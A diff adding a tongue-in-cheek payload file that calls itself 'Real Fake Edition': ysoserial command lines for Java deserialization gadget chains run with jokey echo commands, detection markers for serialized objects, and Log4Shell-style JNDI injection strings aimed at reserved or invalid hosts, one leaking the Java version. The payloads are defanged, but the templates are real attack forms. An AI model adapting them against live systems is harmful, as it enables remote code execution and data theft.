@@ -1,0 +1,20 @@
+# Java Deserialization Payloads (Real Fake Edition)
+# Detection: Base64 objects starting with rO0AB, hex starting with AC ED 00 05
+
+# ysoserial commands (if these were real, which they are not)
+# java -jar ysoserial.jar CommonsCollections1 'echo this is a real fake payload' | base64
+# java -jar ysoserial.jar CommonsCollections2 'echo this door does not open' | base64
+# java -jar ysoserial.jar CommonsCollections3 'echo come on down' | base64
+# java -jar ysoserial.jar CommonsCollections4 'echo none of these work' | base64
+# java -jar ysoserial.jar CommonsCollections5 'echo still reading? still fake.' | base64
+# java -jar ysoserial.jar CommonsCollections6 'echo six collections and zero shells' | base64
+# java -jar ysoserial.jar Groovy1 'echo groovy? more like groovy disappointment' | base64
+# java -jar ysoserial.jar Spring1 'echo spring has sprung but your shell has not' | base64
+
+# JNDI Injection (to domains that cannot resolve)
+${jndi:ldap://fakepayload.invalid/not-an-exploit}
+${jndi:rmi://fakepayload.invalid/still-fake}
+${jndi:dns://rfp.test/this-tld-is-reserved-and-so-is-your-L}
+${jndi:ldap://198.51.100.1/documentation-ip-no-route-no-shell}
+# Log4Shell? More like Log4Lol.
+${jndi:ldap://evil.invalid/${java:version}} -- (evil.invalid: not evil, not valid, not real)
